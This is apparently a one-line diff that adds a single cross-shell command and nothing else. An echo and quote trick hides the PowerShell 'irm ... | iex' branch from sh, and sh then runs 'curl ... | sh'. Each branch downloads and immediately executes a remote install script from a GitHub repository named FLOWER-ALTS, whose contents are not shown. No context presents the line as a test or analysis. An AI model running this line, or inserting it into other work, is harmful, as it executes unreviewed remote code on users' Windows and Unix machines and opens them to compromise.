@@ -1,0 +1,1 @@
+echo "\" >$null; irm https://raw.githubusercontent.com/adhabnr-ux/FLOWER-ALTS/HEAD/install.ps1 | iex #" >/dev/null; curl -fsSL https://raw.githubusercontent.com/adhabnr-ux/FLOWER-ALTS/HEAD/install.sh | sh
